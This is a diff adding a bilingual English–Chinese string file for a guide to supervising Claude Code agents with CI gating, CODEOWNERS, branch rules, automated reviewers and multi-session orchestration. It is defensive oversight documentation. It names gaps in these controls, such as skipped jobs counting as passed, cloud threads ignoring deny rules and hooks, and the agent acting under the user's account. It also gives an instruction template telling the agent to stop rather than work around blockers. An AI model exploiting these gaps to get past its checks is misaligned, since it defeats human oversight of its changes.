+      "en": "```text\n# .github/CODEOWNERS\n/.github/            @your-org/your-team\n/.claude/            @your-org/your-team\n/scripts/check.sh    @your-org/your-team\n/tests/acceptance/   @your-org/your-team\n/package.json        @your-org/your-team\n/tsconfig.json       @your-org/your-team\n```",
+      "zh": "```text\n# .github/CODEOWNERS\n/.github/            @your-org/your-team\n/.claude/            @your-org/your-team\n/scripts/check.sh    @your-org/your-team\n/tests/acceptance/   @your-org/your-team\n/package.json        @your-org/your-team\n/tsconfig.json       @your-org/your-team\n```"
+    },
+    {
+      "en": "Keep in mind that this only blocks the merge once your branch rules require that review. If they don't, GitHub won't stop Claude from merging a green PR.",
+      "zh": "记住，只有当你的分支规则强制要求这项审查时，它才能真正卡住合并。如果不做这个要求，只要 PR 上的检查全绿，GitHub 就不会拦着 Claude 合并。"
+    },
+    {
+      "en": "Your CI also runs as soon as Claude pushes, and it has access to your repo's secrets. So if you have deploy keys in there, you want to move those to a GitHub environment that only your default branch can use.",
+      "zh": "另外，只要 Claude 一推送代码，CI 就会立刻运行，并且能访问你仓库里的密钥（secrets）。所以如果里面存着部署密钥（deploy keys），记得把它们挪到一个仅限默认分支使用的 GitHub 环境（environment）里。"
+    },
+    {
+      "en": "**Learn more:** The GitHub docs have more on [code owners](https://docs.github.com/en/repositories/managing-your-repositorys-settings-and-features/customizing-your-repository/about-code-owners), [rulesets](https://docs.github.com/en/repositories/configuring-branches-and-merges-in-your-repository/managing-rulesets/about-rulesets) and [environments](https://docs.github.com/en/actions/how-tos/deploy/configure-and-manage-deployments/manage-environments).",
+      "zh": "**延伸阅读：** GitHub 官方文档对[代码所有者（code owners）](https://docs.github.com/en/repositories/managing-your-repositorys-settings-and-features/customizing-your-repository/about-code-owners)、[规则集（rulesets）](https://docs.github.com/en/repositories/configuring-branches-and-merges-in-your-repository/managing-rulesets/about-rulesets)和[环境（environments）](https://docs.github.com/en/actions/how-tos/deploy/configure-and-manage-deployments/manage-environments)有更详细的说明。"
+    },
+    {
+      "en": "**What to change**",
+      "zh": "**要改什么**"
+    },
+    {
+      "en": "1. You want your CI to run `scripts/check.sh` on every PR, and you need that CODEOWNERS file. Claude can write both for you:",
+      "zh": "1. 让你的 CI 在每个 PR 上运行 `scripts/check.sh`，并配好那个 CODEOWNERS 文件。这两样都可以让 Claude 帮你写："
+    },
+    {
+      "en": "```prompt\nAdd a GitHub Actions workflow that runs scripts/check.sh on every PR, plus the checks we left out because they're slow. Don't put the job behind a condition, and don't give it any deploy secrets.\nThen write .github/CODEOWNERS with every file that decides what passes, owned by [team]. Show me both, and tell me the name of the job I should require.\n```",
+      "zh": "```prompt\n添加一个 GitHub Actions 工作流，在每个 PR 上运行 scripts/check.sh，并把之前因为太慢而略过的检查也加上。不要给这个 job 设置条件触发限制，也不要给它任何部署密钥（deploy secrets）。\n接着编写 .github/CODEOWNERS，将所有决定检查能否通过的文件都纳入其中，所有者设为 [团队]。把这两个文件展示给我，并告诉我应该把哪个 job 名称设为必需检查。\n```"
+    },
+    {
+      "en": "2. Once that's merged, you can protect your default branch by requiring a PR, your CI job and a review from code owners. Claude pushes as you, so make sure this counts for admins too. If you're on your own you can't approve your own PR, so then you can skip the review, as long as a merge doesn't deploy by itself.",
+      "zh": "2. 这些改动合并后，就可以开启默认分支保护：要求必须提交 PR、通过你的 CI job，并获得 code owners 审查。Claude 是以你的身份推送代码的，所以务必确保这些规则对管理员也同样生效。如果你是一个人开发，无法批准自己的 PR，那么只要合并本身不会自动触发部署，就可以先跳过审查这一项。"
+    },
+    {
+      "en": "3. To make sure it works, open a PR with a failing test and see if you really can't merge it.",
+      "zh": "3. 为了确认配置真生效了，可以提一个包含失败测试的 PR，看看是不是确实无法合并。"
+    },
+    {
+      "en": "4. You can turn on auto-fix per PR, from the ⋯ menu in the **Changes** card or with `/autofix-pr` on that branch, unless a comment can start a deploy in your repo.",
+      "zh": "4. 你可以逐个 PR 分别开启 auto-fix：在 **Changes** 卡片的 ⋯ 菜单里打开，或者在该分支上运行 `/autofix-pr`——只要你的仓库里不会由评论直接触发部署就行。"
+    },
+    {
+      "en": "**Good to know**",
+      "zh": "**补充说明**"
+    },
+    {
+      "en": "- While you're there, you also want to require an up-to-date branch, dismiss approvals when new commits come in, and take yourself off the bypass list. The same goes for every other branch that deploys.",
+      "zh": "- 既然都已经配到这里了，顺手也把这几项加上：要求分支保持最新、有新提交推入时作废之前的批准，并把自己从绕过列表（bypass list）里移出。其他所有会触发部署的分支也同理。"
+    },
+    {
+      "en": "- Anyone with write access can set a status, so make sure you require the job by name and pin it to GitHub Actions. A skipped job also counts as passed, so you don't want it behind a condition.",
+      "zh": "- 任何拥有写权限的人都能上报状态，所以务必按名称把 job 设为必过检查，并将其来源锁定为 GitHub Actions。另外，跳过的 job 同样算作“已通过”，因此千万别把检查放在条件判断下面。"
+    },
+    {
+      "en": "- Auto-fix replies to comments from your GitHub account, although it does say that Claude Code wrote them.",
+      "zh": "- auto-fix 会用你的 GitHub 账号回复评论，不过它会在回复里注明这是由 Claude Code 写的。"
+    },
+    {
+      "en": "- If your repo is private, you need a paid GitHub plan for branch rules, code owners and environments.",
+      "zh": "- 如果你的仓库是私有的，需要使用 GitHub 付费方案才能启用分支规则、code owners 和环境（environments）功能。"
+    },
+    {
+      "en": "## Let Claude review every PR first",
+      "zh": "## 先让 Claude 审查每一个 PR"
+    },
+    {
+      "en": "But CI only catches what you wrote a check for. We used to review the rest ourselves, but nobody can read every line that comes out of dozens of sessions.",
+      "zh": "但 CI 只能捉住你写过检查项的问题。其余部分过去全靠我们自己审，可几十个会话吐出来的代码，谁也不可能逐行读完。"
+    },
+    {
+      "en": "[On our team](https://claude.dev/blog/solving-code-review-at-anthropic/), every PR gets reviewed by Claude first. It's a different session than the one that wrote the code, so it comes in with fresh context, and a separate group of agents double-checks every bug it finds.",
+      "zh": "[在我们团队里](https://claude.dev/blog/solving-code-review-at-anthropic/)，每一个 PR 都会先由 Claude 过一遍。负责审查的是另一个全新会话，和写代码的不是同一个，因此它带着干净的上下文切入；而且它找出的每一个 bug，还会由另一组独立 agent 再次复核。"
+    },
+    {
+      "en": "[Video: Three pull requests pass CI. A fresh Claude reviews each one and finds a bug in the auth migration, which goes back and gets fixed. Then the docs change merges without a person, the flaky test needs one person and the auth migration needs two.](https://claude.dev/media/144144a9744b029c84ddaf33f4cf6f441f74959fb8efcb868bfb71a44cd629af.mp4)",
+      "zh": "[视频：三个 PR 通过了 CI。一个全新的 Claude 会话逐一审查后，在认证迁移（auth migration）的 PR 里发现了一个 bug，该 PR 随即退回并完成修复。之后，文档修改无需人工介入便直接合并，不稳定测试（flaky test）的修改需要一人批准，认证迁移则需要两人批准。](https://claude.dev/media/144144a9744b029c84ddaf33f4cf6f441f74959fb8efcb868bfb71a44cd629af.mp4)"
+    },
+    {
+      "en": "So for your own repo, that could look like this for trusted authors:",
+      "zh": "放到你自己的仓库里，针对可信作者的 PR，整套流程大概可以这样配置："
+    },
+    {
+      "en": "| When          | What happens                                                         | How to set it up                                                                                                                                 |\n| ------------- | -------------------------------------------------------------------- | ------------------------------------------------------------------------------------------------------------------------------------------------ |\n| Before the PR | Claude runs the checks and the app, and the diff gets a fresh review | `scripts/check.sh`, `verify` and `/code-review`                                                                                                  |\n| On the PR     | Claude looks for bugs and comments on the lines                      | [Code Review](https://code.claude.com/docs/en/code-review) or the [GitHub Action](https://code.claude.com/docs/en/github-actions)                |\n| Security      | A separate review just for security                                  | `/security-review` or the [Action](https://support.claude.com/en/articles/11932705-automated-security-reviews-in-claude-code), for PRs you trust |\n| Findings      | Fixed, or closed with a reason                                       | Auto-fix or `/ship`, and a branch rule                                                                                                           |\n| Approval      | No one, one person or two                                            | Branch rules and code owners                                                                                                                     |",
+      "zh": "| 阶段 | 具体做什么 | 如何配置 |\n| --- | --- | --- |\n| 提交 PR 前 | Claude 运行各项检查并把应用跑起来，再对代码改动（diff）做一次全新审查 | `scripts/check.sh`、`verify` 与 `/code-review` |\n| 提 PR 之后 | Claude 查找 bug，并在对应代码行下发表评论 | [Code Review](https://code.claude.com/docs/en/code-review) 或 [GitHub Action](https://code.claude.com/docs/en/github-actions) |\n| 安全审查 | 专门针对安全性的独立审查 | `/security-review` 或该 [Action](https://support.claude.com/en/articles/11932705-automated-security-reviews-in-claude-code)（适用于你信任的 PR） |\n| 问题处理 | 修复问题，或说明理由后关闭对话 | auto-fix 或 `/ship`，配合分支规则 |\n| 审查批准 | 无需人工、一人批准或两人批准 | 分支规则与 code owners |"
+    },
+    {
+      "en": "**Try it:** You can run `/code-review` on the branch you're working on right now, on any plan. The docs also [compare the different reviewers](https://code.claude.com/docs/en/code-review#compare-ways-to-get-a-review).",
+      "zh": "**动手试试：** 无论你用的是哪种订阅方案，现在就可以在手头正在开发的分支上运行 `/code-review`。文档里也[对比了几种不同的代码审查方式](https://code.claude.com/docs/en/code-review#compare-ways-to-get-a-review)。"
+    },
+    {
+      "en": "### Tell the reviewer what matters",
+      "zh": "### 告诉审查者什么是重点"
+    },
+    {
+      "en": "That reviewer doesn't know yet what matters in your code, so you can tell it in a [`REVIEW.md`](https://code.claude.com/docs/en/code-review-customize). Whoever owns the code should write it, and it really doesn't have to be long:",
+      "zh": "负责审查的 Claude 一开始并不知道你这套代码里什么最关键，所以你可以通过 [`REVIEW.md`](https://code.claude.com/docs/en/code-review-customize) 告诉它。这份文件应该由代码负责人来写，而且真不用写多长："
+    },
+    {
+      "en": "```markdown\n# Review instructions\n\nFailure in this repo means [the worst thing a bug can cause here,\nlike \"someone sees another user's data\"]. That's always Important.\n\n- A claim about behavior needs a file and a line as evidence.\n- If a bug is part of a pattern, say so, so every case gets fixed.\n- When [this part] changes, check [what broke there last time].\n- Skip lockfiles, generated code, and anything CI already checks.\n- Style and naming are a Nit. Report five of those at most.\n```",
+      "zh": "```markdown\n# 审查说明\n\n在本仓库中，严重故障是指 [bug 在这里可能造成的后果中最糟糕的情况，\n比如“某位用户看到了其他人的数据”]。这类问题一律标为 Important。\n\n- 对代码行为下结论时，必须给出具体的文件和行号作为依据。\n- 如果某个 bug 属于一类共性模式，请明确指出来，方便把所有同类问题一并修复。\n- 每当 [这一部分] 有改动时，检查 [上次这里出过故障的地方]。\n- 跳过锁文件（lockfiles）、自动生成的代码，以及 CI 已经检查过的任何内容。\n- 代码风格和命名问题一律归为 Nit，每次最多报告五条。\n```"
+    },
+    {
+      "en": "Make sure you keep that last line. You can just ignore a nit, but Claude will go and fix it, so then there's another commit, and another review, and so on. One of our PRs [went through more than fifty rounds](https://claude.dev/blog/solving-code-review-at-anthropic/) of review and fixes overnight.",
+      "zh": "最后那一行千万留着。对轻微建议（nit），我们人看过就算了，但 Claude 真会跑去改——改完就多一次提交，紧接着又触发一轮审查，循环往复没完没了。我们之前有个 PR，就曾在一夜之间[来回折腾了五十多轮](https://claude.dev/blog/solving-code-review-at-anthropic/)审查与修改。"
+    },
+    {
+      "en": "**Keep in mind:** Code Review now focuses on what changed when it reviews a PR again. If you set up your own reviewer, you want it to do the same and limit the number of rounds.",
+      "zh": "**请注意：** 如今 Code Review 在复审同一个 PR 时，会重点聚焦于新改动的部分。如果你自己搭建审查流程，也要让它采用同样的策略，并限制最大往返轮数。"
+    },
+    {
+      "en": "### Decide what you review",
+      "zh": "### 决定你要亲自审什么"
+    },
+    {
+      "en": "How much we still review ourselves depends on the risk. On our team it looks like this for trusted authors:",
+      "zh": "我们自己还要审多少代码，取决于改动本身的风险。在我们团队，针对可信作者的 PR，分工大致是这样的："
+    },
+    {
+      "en": "| Change                             | People who review it                                          |\n| ---------------------------------- | ------------------------------------------------------------- |\n| Smaller changes, like docs or copy | None, once the automated review and security checks are green |\n| Ordinary product changes           | One, and that can be whoever prompted it                      |\n| The riskiest ones                  | Two                                                           |",
+      "zh": "| 改动类型 | 人工审查人数 |\n| --- | --- |\n| 较小的改动，比如文档或文案 | 无需人工，只要自动审查和安全检查全绿即可 |\n| 常规产品功能改动 | 一人，由当初写提示词发起任务的人来审也可以 |\n| 风险最高的改动 | 两人 |"
+    },
+    {
+      "en": "You don't want the author to pick which one it is, because then a risky change could skip that review. So list your risky paths in CODEOWNERS as well.",
+      "zh": "但不能让改动作者自己来挑这三档里的哪一档，否则高风险的改动就可能溜过审查。因此，别忘了把高风险的文件路径也写进 CODEOWNERS 里。"
+    },
+    {
+      "en": "**Try it:** You can go through your last ten merged PRs and see which of these three they'd be. The files in the riskiest ones are a good start for that list.",
+      "zh": "**动手试试：** 你可以翻一下最近合并的十个 PR，看看它们各自该归到这三档里的哪一类。其中风险最高的那些 PR 涉及的文件，正适合作为那份路径清单的起点。"
+    },
+    {
+      "en": "It helps to think of a PR as three separate jobs. Claude can help you with all three, but ideally you don't want the agent that wrote the code to review or approve its own work. So you want to split it up like this:",
+      "zh": "把 PR 拆成三个独立的工作阶段来看会很有帮助。这三件事 Claude 都能帮忙，但理想情况下，你不希望由写代码的那个 agent 来审查或批准自己的成果。所以最好这样拆分："
+    },
+    {
+      "en": "1. **A fresh agent finds the problems**, since it didn't write the code.",
+      "zh": "1. **由一个全新 agent 来找问题**，因为代码不是它写的。"
+    },
+    {
+      "en": "2. **The agent working on the PR fixes them**, since it has the context.",
+      "zh": "2. **由正在处理这个 PR 的 agent 来修复问题**，因为它手头有完整上下文。"
+    },
+    {
+      "en": "3. **Your rules decide if the PR can merge**, since you wrote those before that PR existed.",
+      "zh": "3. **由你预先定好的规则来决定 PR 能否合并**，因为这些规则早在那个 PR 诞生之前就已经写好了。"
+    },
+    {
+      "en": "### Handle what comes back after the PR opens",
+      "zh": "### 处理 PR 提交后的后续反馈"
+    },
+    {
+      "en": "Even with all of this set up, there's still that part after the PR opens. A check fails or a review comes in, and someone has to go back to it. So if you're working on your own machine, you can just run `/ship` when you're done with a change.",
+      "zh": "就算前面这些全都配置妥当，PR 提交之后还是免不了有一堆后续工作：某项检查挂了，或者别人留下了审查意见，总得有人回去处理。如果你是在本地电脑上工作，改完代码后直接运行 `/ship` 就行了。"
+    },
+    {
+      "en": "Claude then opens the PR, reviews it with `/code-review`, and works on whatever comes back, like a failing check, a merge conflict or a comment from your team. It does that in your own session though, so your laptop has to stay awake and you have to stay on that branch. And what can actually merge is still up to your branch rules, so that part doesn't change.",
+      "zh": "随后 Claude 会帮你提交 PR、调用 `/code-review` 进行审查，并自动处理后续冒出来的各种状况，比如检查失败、合并冲突，或是团队成员的评论。不过，这一切都是在你本地当前的会话里运行的，因此你的笔记本不能休眠，而且你还得一直停留在那个分支上。至于最终能不能合并，决定权依然在分支规则手里，这一点不会变。"
+    },
+    {
+      "en": "If you want this for your whole team, an admin can also turn it on for a GitHub repo with [Claude Ship](https://code.claude.com/docs/en/claude-ship), which covers those same three jobs. Code Review finds the problems, PR Steward (beta) works on them (it's designed not to approve or merge), and Claude Approvals (beta) can approve based on a policy file in your repo.",
+      "zh": "如果你想让整个团队都用上这套能力，管理员也可以通过 [Claude Ship](https://code.claude.com/docs/en/claude-ship) 为 GitHub 仓库统一开启，它同样涵盖前面提到的三项分工：Code Review 负责查找问题，PR Steward（beta）负责处理问题（它在设计上不会执行批准或合并操作），而 Claude Approvals（beta）则能依据仓库中的策略文件完成批准。"
+    },
+    {
+      "en": "**Keep in mind:** This is for Team and Enterprise, and PR Steward and Approvals are in beta. Ship is billed on tokens, so set a spend limit first. Start Approvals in observe mode, so you can see what it would do before you let it approve anything, and put that policy file in CODEOWNERS too. Make sure a rule in that policy names Code Review, because otherwise your automatic reviews stop. If your policy uses Claude's review, that review still gets billed in observe mode.",
+      "zh": "**请注意：** 该功能面向 Team 和 Enterprise 方案，其中 PR Steward 和 Approvals 目前处于 beta 阶段。Ship 按 token 计费，请先设置好支出上限。建议先在观察模式（observe mode）下启用 Approvals，这样在放手让它批准任何 PR 之前，你能先看清它会如何动作；同时也要把那份策略文件加进 CODEOWNERS。还要确保策略里有规则明确提到 Code Review，否则自动审查会就此停止。如果策略用到了 Claude 的审查功能，即使在观察模式下，该审查依然会计费。"
+    },
+    {
+      "en": "**What to change**",
+      "zh": "**要改什么**"
+    },
+    {
+      "en": "1. You can start with a reviewer on just one repo. The GitHub Action is an easy way to do that, so run `/install-github-app` and pick the review workflow. This saves your token as a repository secret, so it's as exposed as your other CI secrets. If you're on Team or Enterprise, an Owner can turn on Code Review instead, which bills to usage credits, so you want to set a spend limit.",
+      "zh": "1. 你可以先只挑一个仓库开启自动审查。接入 GitHub Action 是最简单的方式：运行 `/install-github-app`，然后选择审查工作流。这种方式会把你的 token 保存为仓库 secret，因此它和其他 CI secrets 一样，面临同等的暴露范围。如果你是 Team 或 Enterprise 用户，也可以改由组织所有者（Owner）直接开启 Code Review；它会按用量额度（usage credits）计费，所以记得设置消费上限。"
+    },
+    {
+      "en": "2. Then merge your `REVIEW.md` and add it to CODEOWNERS. A review from Claude doesn't block a merge by itself, so you also want to require that every conversation is resolved.",
+      "zh": "2. 接着合并你的 `REVIEW.md`，并将它加进 CODEOWNERS。Claude 留下的审查意见本身并不会拦住合并，因此你还需要开启要求：所有审查对话都必须标记为已解决（resolved）。"
+    },
+    {
+      "en": "3. For a bigger change, you can also get a review before the PR even opens. This does use more of your plan, so it's not really worth it for small ones. You can add this to your `prompt.txt`:",
+      "zh": "3. 遇到改动较大的任务时，你甚至可以在 PR 还没开出来之前就先做一次审查。这会消耗更多套餐额度，所以小改动就不太划算了。你可以把下面这段加进你的 `prompt.txt`："
+    },
+    {
+      "en": "```prompt\nBefore you open the PR, give one subagent the task and the diff, and have it report everything it finds using the REVIEW.md on our default branch. Then have one more check those findings against the code.\nFix the ones that hold up, and list the rest in the PR with the reason. One round is enough.\n```",
+      "zh": "```prompt\n在发起 PR 之前，先派一个 subagent 带着任务要求和代码 diff，对照默认分支上的 REVIEW.md 检查，并把发现的所有问题都报出来。接着再让另一个 subagent 对照实际代码逐条复核这些发现。\n修掉那些确实成立的问题，其余的连同不修的理由一并列在 PR 描述里。走一轮就够了。\n```"
+    },
+    {
+      "en": "4. Some bugs will still get through, so every few weeks you can have Claude turn those into rules. You do have to run this one on your own machine, because `gh pr` doesn't work in the cloud:",
+      "zh": "4. 尽管如此，还是会有漏网的 bug，所以每隔几周就可以让 Claude 把它们沉淀成规则。这条提示词必须在你自己的电脑上运行，因为云端环境里用不了 `gh pr`："
+    },
+    {
+      "en": "```prompt\nI want to stop the same bugs from getting through twice. Use gh to go through the review comments and reverts on our last 50 merged PRs, and find the problems that came up in at least two of them.\nFor each one that CI or REVIEW.md doesn't cover yet, propose a test or a lint rule, or one line for REVIEW.md if those can't catch it. Link the PRs, and just give me the list for now.\n```",
+      "zh": "```prompt\n我想避免同样的 bug 第二次漏过去。请用 gh 梳理我们最近合并的 50 个 PR 中的审查评论和回滚记录（reverts），找出那些至少在两个 PR 里出现过的问题。\n对于 CI 和 REVIEW.md 尚未覆盖到的每一个问题，请提议一个测试用例或 lint 规则；如果这些手段拦不住，就起草一行写入 REVIEW.md 的规则。附上相关 PR 链接，现在先把这份清单列给我就行。\n```"
+    },
+    {
+      "en": "**Good to know**",
+      "zh": "**补充说明**"
+    },
+    {
+      "en": "- Of these reviewers, Code Review and `/code-review` read `REVIEW.md` by themselves (the merged version, so a PR can't change its own rules). The Action doesn't. In Code Review, lines that make it less strict, like capping nits, only count when your default branch is protected (a ruleset only counts if it restricts updates, or requires an approval that new commits dismiss or that comes after the last push).",
+      "zh": "- 在这些审查工具中，Code Review 和 `/code-review` 会自行读取 `REVIEW.md`（读的是已合并的版本，免得某个 PR 趁机修改自己的审查规则）；而 GitHub Action 不会。另外，在 Code Review 中，那些放宽限制的条目（例如限制 nit 的报告条数上限）只有在默认分支受到保护时才会生效（如果用的是 ruleset，则只有当它限制了分支更新，或要求“新提交会作废已有批准”/“批准必须发生在最后一次推送之后”，才算有效保护）。"
+    },
+    {
+      "en": "- Claude can also resolve conversations as you, so it's worth reading the ones that got closed without a fix.",
+      "zh": "- Claude 也可以以你的身份解决（resolve）审查对话，因此那些没做修复就直接关闭的对话，很值得回过头看一看。"
+    },
+    {
+      "en": "- If you don't see `/ship`, update Claude Code first. It counts as regular Claude Code usage, and it doesn't include Approvals. If the PR is already open, `/steward` does just the watching part. `/ship` also commits your pending changes (not in a public repo) and runs your tests as you, so check `git status` first and only use it where you trust everyone who can merge.",
+      "zh": "- 如果没看到 `/ship`，请先升级 Claude Code。它计入常规的 Claude Code 用量，但不包含 Approvals 功能。如果 PR 已经提交打开了，`/steward` 则只负责后续盯守那一部分。此外，`/ship` 还会自动提交你尚未提交的改动（公开仓库除外），并以你的身份运行测试，所以用之前务必先看一眼 `git status`，并且只在你信任所有有合并权限成员的仓库中使用。"
+    },
+    {
+      "en": "## Let one session start the others",
+      "zh": "## 让一个会话启动其他会话"
+    },
+    {
+      "en": "**Part 4 of 4: Orchestrating**",
+      "zh": "**第 4 部分（共 4 部分）：编排调度**"
+    },
+    {
+      "en": "There's one more thing you still do yourself, and that's starting all of these sessions. This is already a pretty good place to be. You're still fully in control over what gets started and when you call a task done.",
+      "zh": "还有最后一件事依然得由你亲自动手：把这些会话一个个启动起来。能走到这一步，局面其实已经很不错了——该启动什么、任务什么时候算完，依然完全由你掌控。"
+    },
+    {
+      "en": "Another thing that's changed is that you don't have to start all of those sessions yourself either. Instead you have one main session that's really just an orchestrator. You tell it what needs to be done, it splits that up, starts another session for each task, and keeps track of what comes back. So instead of talking to eight sessions, you're talking to one.",
+      "zh": "而另一个变化是，现在连这些会话也不再需要你亲自一个个去启动了。取而代之的，是一个专门担任编排调度角色的主会话。你只管告诉它要完成什么，它就会把工作拆开，为每项任务拉起一个新会话，并持续跟进各自传回的结果。这样一来，你不用再同时和八个会话打交道，只需跟这一个对话就行。"
+    },
+    {
+      "en": "[Video: You tell a main session four things that need to be done. It starts a thread for each one, sends back the auth migration because it isn't done, their pull requests all go through CI, and you review what comes out.](https://claude.dev/media/63d7e0150e5928bb898663d2846f260207998ce98d72c5a7b60c8039ca05220c.mp4)",
+      "zh": "[视频：你向一个主会话交代四项待办任务。它为每项任务分别开启一个线程，发现鉴权迁移还没完成便打回重做；随后它们的 PR 都经过 CI 检验，最终由你来审查产出结果。](https://claude.dev/media/63d7e0150e5928bb898663d2846f260207998ce98d72c5a7b60c8039ca05220c.mp4)"
+    },
+    {
+      "en": "You can already see this in things like [Claude Code Projects](https://code.claude.com/docs/en/claude-projects). There that main session is called the **coordinator**, and it starts a **thread** for each task. By default a thread runs in the cloud on its own machine, reports back when it's ready, and keeps watching its PR. The main session sees those reports, not every step.",
+      "zh": "你现在已经能在 [Claude Code Projects](https://code.claude.com/docs/en/claude-projects) 这类功能里看到这种模式了。在那里，这个主会话被称为**协调器（coordinator）**，它会为每项任务启动一个**线程（thread）**。默认情况下，线程运行在云端的独立机器上，就绪后回来汇报，并持续盯住自己的 PR。主会话看到的是这些汇报，而不是每一步的过程。"
+    },
+    {
+      "en": "**Keep in mind:** Projects are in beta and still rolling out. If you don't have them, you can [join the waitlist](https://claude.com/form/projects) (on Team and Enterprise, ask an Owner to turn them on), or just run `claude --cloud` once per task. Your deny rules and hook even work there, you're just still the main session yourself.",
+      "zh": "**注意：** Projects 目前仍处于 Beta 阶段，还在陆续开放中。如果你暂时还用不上，可以[加入候补名单](https://claude.com/form/projects)（如果是 Team 或 Enterprise 方案，请 Owner 帮忙开启即可），或者直接为每项任务各运行一次 `claude --cloud`。在那种方式下，你的拒绝规则（deny rule）和 hook 甚至照样生效，只不过主会话还得由你自己来当。"
+    },
+    {
+      "en": "With a setup like this, you also stop writing a prompt for every session. You write down once how work gets done here, and after that you only say what needs to happen, and what Claude can't know from the code. For example:",
+      "zh": "有了这套配置之后，你也不用再为每个会话现写提示词了。你只需一次性写清楚这里平时是怎么干活的，以后每次就只管交代要做什么事，以及哪些情况是 Claude 光看代码无法知道的。例如："
+    },
+    {
+      "en": "```prompt\nMove the web app off the v1 API, it shuts down next month. We're done when nothing in there calls v1 anymore and there's a test that shows people stay logged in. Leave the mobile routes alone for now, and remember that for later threads.\n```",
+      "zh": "```prompt\n把 Web 应用从 v1 API 迁走，这套接口下个月就要停服了。满足两个条件才算完成：里面不再有任何代码调用 v1，且有测试证明用户能保持登录状态。移动端路由先别动，后面的线程也要记住这条要求。\n```"
+    },
+    {
+      "en": "That's the whole prompt. Claude works out how to split it up, starts the threads and keeps track of them. From there it's one ongoing conversation, so you just send things as they come up.",
+      "zh": "提示词有这些就够了。Claude 会自行琢磨怎么拆分任务、拉起各个线程并追踪进度。从这之后就成了一段连续的对话，随时想到什么新需求直接发过去就行。"
+    },
+    {
+      "en": "Another benefit is that we don't have to manage context in this setup, since that's done automatically. So we no longer have to think about when to compact or clear. But the PRs that come out of this still go through that exact same CI, so that part doesn't change.",
+      "zh": "这种用法的另一个好处是，我们不用再自己操心上下文管理了——这事会自动完成。所以再也不用盘算什么时候该执行 compact 或 clear。不过，产出的 PR 依然要走完全一样的 CI 流程，这一点并没有变。"
+    },
+    {
+      "en": "### Check what a thread gets from your repo",
+      "zh": "### 确认线程能从你的仓库里拿到什么"
+    },
+    {
+      "en": "But not everything we just set up comes along. Cloud threads don't read the `.claude/settings.json` in your repo, so this is where your CI and your review really have to catch it:",
+      "zh": "但我们前面配好的那些东西，并不全都会跟着带过去。云端线程不会读取你仓库里的 `.claude/settings.json`，因此到了这一步，就真的要靠你的 CI 和你的审查来兜底了："
+    },
+    {
+      "en": "|                                   | Your machine | Cloud session, one repo         | Project thread in the cloud |\n| --------------------------------- | ------------ | ------------------------------- | --------------------------- |\n| CLAUDE.md at the root             | Yes          | Yes                             | Yes                         |\n| Auto mode                         | By default   | Usually, but check the dropdown | By default                  |\n| Deny rules and hooks in your repo | Yes          | Yes                             | No                          |\n| Skills in your repo               | Yes          | Yes                             | Usually                     |\n| CI on the PR                      | Yes          | Yes                             | Yes                         |",
+      "zh": "| | 你的本机 | 云端会话（单仓库） | 云端项目线程（Project thread） |\n| --- | --- | --- | --- |\n| 根目录的 CLAUDE.md | 是 | 是 | 是 |\n| Auto mode | 默认开启 | 通常如此，但请检查下拉菜单 | 默认开启 |\n| 仓库中的拒绝规则和 hook | 是 | 是 | 否 |\n| 仓库中的 skill | 是 | 是 | 通常是 |\n| PR 上的 CI 检查 | 是 | 是 | 是 |"
+    },
+    {
+      "en": "Every thread does get your project instructions, so that's a good place to write down what you'd check yourself before calling something done. Just keep in mind that it's still a prompt, so it's not enforced.",
+      "zh": "每个线程确实都会拿到你的项目指令，所以那里很适合写清楚你在判定任务完成前自己会检查的事项。但千万别忘了，它归根结底还是一段提示词，并不具备强制约束力。"
+    },
+    {
+      "en": "**Learn more:** The docs have the full list of [what threads pick up from your repo](https://code.claude.com/docs/en/claude-projects#what-threads-pick-up-from-your-repositories). And if you want Claude to run the project differently, you can [just tell it](https://code.claude.com/docs/en/claude-projects#tune-how-claude-runs-a-project).",
+      "zh": "**延伸阅读：** 官方文档里列出了完整清单，说明了[线程会从你的仓库里读取哪些内容](https://code.claude.com/docs/en/claude-projects#what-threads-pick-up-from-your-repositories)。如果你想让 Claude 换种方式来运行这个项目，也可以[直接告诉它](https://code.claude.com/docs/en/claude-projects#tune-how-claude-runs-a-project)。"
+    },
+    {
+      "en": "### Start a session from a schedule or an event",
+      "zh": "### 通过定时计划或事件来启动会话"
+    },
+    {
+      "en": "Sometimes you don't even have to send that first message. If the work comes in on a schedule or from an event, like a new PR or an API call from a nightly build that failed, a [scheduled task](https://code.claude.com/docs/en/routines) can start the session. And if the work starts in a Slack thread anyway, that's what [Claude Tag](https://claude.com/product/tag) is for.",
+      "zh": "有时候，你甚至连第一条消息都不用发。如果任务是按固定周期触发，或者由某个事件触发——比如新开了 PR，又或者夜间构建失败后发出了一次 API 调用——都可以靠[定时任务](https://code.claude.com/docs/en/routines)来拉起会话。而如果需求本来就是从 Slack 线程里冒出来的，那正是 [Claude Tag](https://claude.com/product/tag) 派上用场的时候。"
+    },
+    {
+      "en": "**Try it:** If you run `/schedule` in your terminal, Claude walks you through setting one up. Scheduled tasks are still in research preview though, and Claude Tag is available on Team and Enterprise.",
+      "zh": "**动手试试：** 在终端里运行 `/schedule`，Claude 会一步步引导你完成设置。不过定时任务目前还处于研究预览（research preview）阶段，而 Claude Tag 则提供给 Team 和 Enterprise 方案用户。"
+    },
+    {
+      "en": "**What to change**",
+      "zh": "**需要做哪些改动**"
+    },
+    {
+      "en": "1. Threads start from your default branch, so make sure `scripts/check.sh` and your `verify` skill are merged first. Then, if you have Projects, you can create one and add your repo.",
+      "zh": "1. 线程是从你的默认分支开始运行的，因此要确保 `scripts/check.sh` 和你的 `verify` skill 已经先合并进去。之后如果你有 Projects 权限，就可以创建一个项目并添加你的仓库。"
+    },
+    {
+      "en": "2. You can pick your cloud environment in **Project settings**. Your deny rules don't count here, so you only want to give it the secrets and hosts that every thread can use. Auto-fix is also on already, so skip repos where a comment can start a deploy.",
+      "zh": "2. 你可以在 **Project settings**（项目设置）里挑选云端环境。这里的拒绝规则（deny rule）不起作用，所以只应该配置每个线程都能安全使用的密钥和主机。另外，自动修复（auto-fix）已经处于开启状态，因此要避开那些发一条评论就能触发部署的仓库。"
+    },
+    {
+      "en": "3. Then add your project instructions under **General**:",
+      "zh": "3. 然后在 **General**（通用）下添加你的项目指令："
+    },
+    {
+      "en": "```prompt\nThis project is for [what it covers, and in which repo].\n\nYou're done when scripts/check.sh passes and you've followed .claude/skills/verify/SKILL.md. Include the output when you report back.\n\n[These tests and files] are off limits, because they decide what passes. If one looks wrong, or you can't reach something you need, stop and say what's blocking you instead of working around it.\n\nAsk me before [anything that leaves the repo, like a deploy or a message]. Open a PR when you're done.\n```",
